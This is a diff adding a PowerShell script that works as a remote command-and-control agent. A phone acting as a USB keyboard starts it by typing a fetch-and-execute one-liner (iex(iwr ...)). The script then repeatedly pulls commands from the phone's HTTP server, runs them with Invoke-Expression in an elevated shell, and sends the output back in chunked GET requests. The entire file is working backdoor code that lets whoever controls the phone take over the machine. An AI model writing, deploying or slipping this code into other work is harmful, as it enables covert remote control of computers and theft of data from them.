@@ -1,0 +1,84 @@
+# agent.ps1 -- temporary command channel (English only, on purpose)
+#
+# Runs inside an elevated PowerShell window. Closing the window ends it.
+# No registry writes, no persistence.
+#
+# Started by the phone over USB HID:
+#   iex(iwr http://__PHONE_IP__:8080/agent -useb)
+#
+# Protocol:
+#   GET  /cmd.txt                     phone writes a command, this side picks it up
+#   GET  /cgi-bin/log?d=...           send output back
+#   GET  /cgi-bin/ack                 clear the command slot
+#
+# NOTE: everything user-visible and everything sent over HTTP is ASCII/English
+#       on purpose -- Chinese gets mangled across the PowerShell console (GBK)
+#       and the HTTP round trip.
+
+$ErrorActionPreference = 'Continue'
+$Base = 'http://__PHONE_IP__:8080'
+$PollSec = 2
+
+function Send-Back($text) {
+    $text = [string]$text
+    if ([string]::IsNullOrEmpty($text)) { $text = '(no output)' }
+    # chunk it so the URL never gets too long
+    $chunks = [regex]::Matches($text, '(?s).{1,1200}')
+    foreach ($c in $chunks) {
+        $u = "$Base/cgi-bin/log?d=" + [uri]::EscapeDataString($c.Value)
+        try { Invoke-WebRequest $u -UseBasicParsing -TimeoutSec 10 | Out-Null } catch { }
+    }
+}
+
+Write-Host ""
+Write-Host "==============================================" -ForegroundColor Cyan
+Write-Host "  Remote command channel is up" -ForegroundColor Green
+Write-Host "==============================================" -ForegroundColor Cyan
+Write-Host "  Host: $env:COMPUTERNAME   User: $env:USERNAME" -ForegroundColor Gray
+Write-Host "  Waiting for commands... (Ctrl+C to quit)" -ForegroundColor Yellow
+Write-Host ""
+
+Send-Back "[agent] connected: $env:COMPUTERNAME / $env:USERNAME / $([Environment]::Is64BitOperatingSystem)"
+
+$lastSeen = ''
+while ($true) {
+    $cmd = ''
+    try {
+        $raw = (Invoke-WebRequest "$Base/cmd.txt" -UseBasicParsing -TimeoutSec 5).Content
+        # decode defensively regardless of response encoding
+        if ($raw -is [byte[]]) {
+            $cmd = [Text.Encoding]::UTF8.GetString($raw)
+        } else {
+            $bytes = [Text.Encoding]::Default.GetBytes([string]$raw)
+            $cmd = [Text.Encoding]::UTF8.GetString($bytes)
+        }
+        if ($cmd) { $cmd = $cmd.Trim() }
+    } catch { }
+
+    # empty slot = previous command was acked; reset the dedup marker so the
+    # SAME command can be sent again (otherwise the 2nd one gets silently dropped)
+    if (-not $cmd) { $lastSeen = '' }
+
+    if ($cmd -and $cmd -ne $lastSeen -and $cmd -ne '__IDLE__') {
+        $lastSeen = $cmd
+        Write-Host "[exec] $cmd" -ForegroundColor Cyan
+        # send a "started" marker first so the phone is not left waiting blindly
+        Send-Back "[start] $cmd"
+
+        $started = Get-Date
+        try {
+            $out = Invoke-Expression $cmd 2>&1 | Out-String
+        } catch {
+            $out = "ERROR: $($_.Exception.Message)"
+        }
+        $elapsed = [math]::Round(((Get-Date) - $started).TotalSeconds, 2)
+        if ([string]::IsNullOrWhiteSpace($out)) { $out = "(command executed, no text output)" }
+
+        Send-Back "`$ $cmd`n$out`n[${elapsed}s]"
+
+        # tell the phone to clear the command slot
+        try { Invoke-WebRequest "$Base/cgi-bin/ack" -UseBasicParsing -TimeoutSec 5 | Out-Null } catch { }
+    }
+
+    Start-Sleep -Seconds $PollSec
+}
